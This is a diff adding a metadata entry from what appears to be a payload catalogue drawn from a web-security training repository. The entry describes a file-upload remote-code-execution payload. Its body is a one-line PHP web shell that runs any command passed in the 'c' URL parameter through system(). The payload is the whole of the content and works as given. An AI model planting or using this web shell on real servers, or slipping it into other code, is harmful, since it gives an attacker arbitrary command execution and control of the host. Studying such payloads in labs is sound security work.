@@ -1,0 +1,24 @@
+id: wsa/rce/file_upload-01.php
+title: file_upload-01.php
+category: Payloads
+tool: null
+vuln_class: Rce
+tags:
+- wsa
+- rce
+- php
+source_repo: Web-Security-Academy-Series
+source_path: rce/file_upload-01.php
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/rce/file_upload-01.php
+source_license: GPL-3.0-or-later
+upstream_hash: 23d25d1d87093115f59e0e58f3894aceeb48e9c151ae8d3364aaf37b716f2bf3
+ingest_hash: b16bb8799435b5fcc0203345ae8f3d2c33fdfe927f23482edb67e879e8d4a44f
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # file_upload-01.php
+
+  ```php
+  <?php system($_GET['c']); ?>
+  ```
